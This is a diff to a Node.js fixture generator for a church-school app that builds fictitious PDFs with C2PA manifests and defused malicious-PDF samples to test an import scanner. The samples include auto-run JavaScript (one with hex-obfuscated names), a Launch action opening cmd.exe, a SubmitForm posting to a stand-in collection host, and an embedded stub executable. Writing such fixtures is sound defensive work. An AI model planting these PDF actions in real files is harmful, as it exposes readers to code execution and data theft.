@@ -4,7 +4,7 @@
 // Nenhum conteúdo real de igreja ou aluno é usado.
 import { mkdirSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
-import { zipSync, strToU8 } from "fflate";
+import { zipSync, strToU8, zlibSync } from "fflate";
 
 const dir = process.argv[2] ?? "tests/fixtures/importacao";
 mkdirSync(dir, { recursive: true });
@@ -131,6 +131,89 @@ writeFileSync(join(dir, "prova-gabarito-separado.pdf"), makePdf([QUESTOES_SEM_RE
 writeFileSync(join(dir, "prova-discursiva.pdf"), makePdf(paginate(DISCURSIVA)));
 writeFileSync(join(dir, "prova-escaneada.pdf"), makePdf([[], []], { image: true }));
 writeFileSync(join(dir, "arquivo-invalido.pdf"), Buffer.from("Este arquivo não é um PDF de verdade.\n", "utf8"));
+
+// ---------- Missão 03.1: PDFs com Content Credentials (C2PA) e PDFs maliciosos (todos fictícios) ----------
+// Monta um PDF a partir de objetos: string (dicionário) ou {dict, stream}. O objeto 1 é sempre o catálogo.
+// Com `objStm`, os objetos sem stream vão para um object stream compactado e a tabela vira um xref stream,
+// como fazem o Acrobat e outros editores modernos.
+function buildPdf(objects, { objStm = false } = {}) {
+  const parts = [Buffer.from("%PDF-1.7\n%\xe2\xe3\xcf\xd3\n", "latin1")];
+  let pos = parts[0].length;
+  const entries = [[0, 0, 65535]];
+  const push = buf => { parts.push(buf); pos += buf.length; };
+  const plain = [], packed = [];
+  objects.forEach((o, i) => ((objStm && typeof o === "string") ? packed : plain).push([i + 1, o]));
+  for (const [n, o] of plain) {
+    entries[n] = [1, pos, 0];
+    push(typeof o === "string" ? Buffer.from(`${n} 0 obj\n${o}\nendobj\n`, "latin1")
+      : Buffer.concat([Buffer.from(`${n} 0 obj\n${o.dict.replace("__LEN__", String(o.stream.length))}\nstream\n`, "latin1"), o.stream, Buffer.from("\nendstream\nendobj\n", "latin1")]));
+  }
+  if (!objStm) {
+    const size = objects.length + 1;
+    const xref = "xref\n0 " + size + "\n0000000000 65535 f \n" + entries.slice(1).map(e => String(e[1]).padStart(10, "0") + " 00000 n \n").join("");
+    push(Buffer.from(xref + `trailer\n<< /Size ${size} /Root 1 0 R >>\nstartxref\n${pos - xref.length}\n%%EOF\n`, "latin1"));
+    return Buffer.concat(parts);
+  }
+  const stmNum = objects.length + 1, xrefNum = objects.length + 2;
+  let head = "", body = "";
+  packed.forEach(([n, o], i) => { head += n + " " + body.length + " "; body += o + "\n"; entries[n] = [2, stmNum, i]; });
+  const raw = Buffer.from(head + body, "latin1"), z = Buffer.from(zlibSync(raw));
+  entries[stmNum] = [1, pos, 0];
+  push(Buffer.concat([Buffer.from(`${stmNum} 0 obj\n<< /Type /ObjStm /N ${packed.length} /First ${head.length} /Filter /FlateDecode /Length ${z.length} >>\nstream\n`, "latin1"), z, Buffer.from("\nendstream\nendobj\n", "latin1")]));
+  entries[xrefNum] = [1, pos, 0];
+  const rows = Buffer.alloc((xrefNum + 1) * 7);
+  entries.forEach((e, i) => { if (!e) return; rows[i * 7] = e[0]; rows.writeUInt32BE(e[1], i * 7 + 1); rows.writeUInt16BE(e[2], i * 7 + 5); });
+  const xz = Buffer.from(zlibSync(rows));
+  const xrefAt = pos;
+  push(Buffer.concat([Buffer.from(`${xrefNum} 0 obj\n<< /Type /XRef /Size ${xrefNum + 1} /W [1 4 2] /Root 1 0 R /Filter /FlateDecode /Length ${xz.length} >>\nstream\n`, "latin1"), xz, Buffer.from("\nendstream\nendobj\n", "latin1")]));
+  push(Buffer.from(`startxref\n${xrefAt}\n%%EOF\n`, "latin1"));
+  return Buffer.concat(parts);
+}
+
+// Caixa JUMBF mínima de um manifesto C2PA ("jumb" > "jumd" com o UUID e o rótulo "c2pa").
+function jumbfC2pa() {
+  const box = (type, payload) => { const b = Buffer.alloc(8 + payload.length); b.writeUInt32BE(b.length, 0); b.write(type, 4, "latin1"); payload.copy(b, 8); return b; };
+  const uuid = Buffer.from("6332706100110010800000aa00389b71", "hex");
+  const jumd = box("jumd", Buffer.concat([uuid, Buffer.from([0x03]), Buffer.from("c2pa\0", "latin1")]));
+  const claim = box("json", Buffer.from(JSON.stringify({ claim_generator: "Gerador fictício de testes EBD Manager", title: "prova-ficticia.pdf", assertions: ["c2pa.actions"] })));
+  return box("jumb", Buffer.concat([jumd, claim]));
+}
+
+const PAGE_TEXT = ["Avaliação Fictícia com Content Credentials", "1. Quem construiu a arca?", "A) Moisés", "B) Noé", "Resposta: B", "Referência: Gênesis 6:14"];
+const pageContent = Buffer.from("BT /F1 11 Tf 14 TL 56 790 Td\n" + PAGE_TEXT.map(l => pdfString(l) + " Tj T*").join("\n") + "\nET", "latin1");
+// Objetos 2 a 5 comuns: páginas, página, conteúdo, fonte. `extra` acrescenta objetos a partir do 6.
+function docWith({ catalog = "", page = "", extra = [], objStm = false } = {}) {
+  return buildPdf([
+    `<< /Type /Catalog /Pages 2 0 R ${catalog} >>`,
+    "<< /Type /Pages /Kids [3 0 R] /Count 1 >>",
+    `<< /Type /Page /Parent 2 0 R /MediaBox [0 0 595 842] /Resources << /Font << /F1 5 0 R >> >> /Contents 4 0 R ${page} >>`,
+    { dict: "<< /Length __LEN__ >>", stream: pageContent },
+    "<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica /Encoding /WinAnsiEncoding >>",
+    ...extra,
+  ], { objStm });
+}
+const embedded = (bytes, subtype = "/application#2Fc2pa", compress = true) => {
+  const data = compress ? Buffer.from(zlibSync(bytes)) : bytes;
+  return { dict: `<< /Type /EmbeddedFile /Subtype ${subtype} /Length __LEN__ ${compress ? "/Filter /FlateDecode " : ""}/Params << /Size ${bytes.length} >> >>`, stream: data };
+};
+const filespec = (name, rel = "/C2PA_Manifest", ef = 7) => `<< /Type /Filespec /F (${name}) /UF (${name}) /Desc (Content Credentials) /AFRelationship ${rel} /EF << /F ${ef} 0 R >> >>`;
+const C2PA_CATALOG = "/AF [6 0 R] /Names << /EmbeddedFiles << /Names [(manifest.c2pa) 6 0 R] >> >>";
+
+writeFileSync(join(dir, "prova-content-credentials.pdf"), docWith({ catalog: C2PA_CATALOG, extra: [filespec("manifest.c2pa"), embedded(jumbfC2pa())] }));
+writeFileSync(join(dir, "prova-content-credentials-objstm.pdf"), docWith({ catalog: C2PA_CATALOG, extra: [filespec("manifest.c2pa"), embedded(jumbfC2pa())], objStm: true }));
+writeFileSync(join(dir, "prova-com-link.pdf"), docWith({ page: "/Annots [6 0 R]", extra: ["<< /Type /Annot /Subtype /Link /Rect [56 700 300 720] /A << /S /URI /URI (https://www.bibliaonline.com.br/) >> >>"] }));
+const MZ = Buffer.concat([Buffer.from("MZ\x90\x00", "latin1"), Buffer.alloc(60, 0), Buffer.from("This program cannot be run in DOS mode.", "latin1")]);
+writeFileSync(join(dir, "malicioso-javascript.pdf"), docWith({ catalog: "/OpenAction 6 0 R", extra: ["<< /Type /Action /S /JavaScript /JS (app.alert\\('teste'\\)) >>"] }));
+writeFileSync(join(dir, "malicioso-javascript-oculto.pdf"), docWith({ catalog: "/OpenAction 6 0 R", extra: ["<< /Type /Action /S /J#61vaScript /J#53 (app.alert\\(1\\)) >>"], objStm: true }));
+writeFileSync(join(dir, "malicioso-launch.pdf"), docWith({ catalog: "/OpenAction << /S /Launch /F (cmd.exe) >>" }));
+writeFileSync(join(dir, "malicioso-submitform.pdf"), docWith({ page: "/AA << /O << /S /SubmitForm /F (https://exemplo.invalid/coleta) >> >>" }));
+writeFileSync(join(dir, "malicioso-uri-automatico.pdf"), docWith({ catalog: "/OpenAction << /S /URI /URI (https://exemplo.invalid/) >>" }));
+writeFileSync(join(dir, "malicioso-xfa.pdf"), docWith({ catalog: "/AcroForm << /Fields [] /XFA 6 0 R >>", extra: [{ dict: "<< /Length __LEN__ >>", stream: Buffer.from("<xdp:xdp/>") }] }));
+writeFileSync(join(dir, "malicioso-anexo-exe.pdf"), docWith({ catalog: "/Names << /EmbeddedFiles << /Names [(atualizacao.exe) 6 0 R] >> >>", extra: [filespec("atualizacao.exe", "/Unspecified"), embedded(MZ, "/application#2Foctet-stream")] }));
+writeFileSync(join(dir, "malicioso-anexo-comum.pdf"), docWith({ catalog: "/Names << /EmbeddedFiles << /Names [(respostas.txt) 6 0 R] >> >>", extra: [filespec("respostas.txt", "/Data"), embedded(Buffer.from("1-B 2-C"), "/text#2Fplain")] }));
+writeFileSync(join(dir, "malicioso-c2pa-falso.pdf"), docWith({ catalog: C2PA_CATALOG, extra: [filespec("manifest.c2pa"), embedded(MZ)] }));
+writeFileSync(join(dir, "malicioso-c2pa-executavel.pdf"), docWith({ catalog: "/AF [6 0 R]", extra: [filespec("manifest.exe"), embedded(jumbfC2pa())] }));
+writeFileSync(join(dir, "malicioso-anexo-sem-filespec.pdf"), docWith({ extra: [embedded(MZ, "/application#2Foctet-stream")] }));
 
 // ---------- DOCX com numeração automática do Word ----------
 const esc = s => s.replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
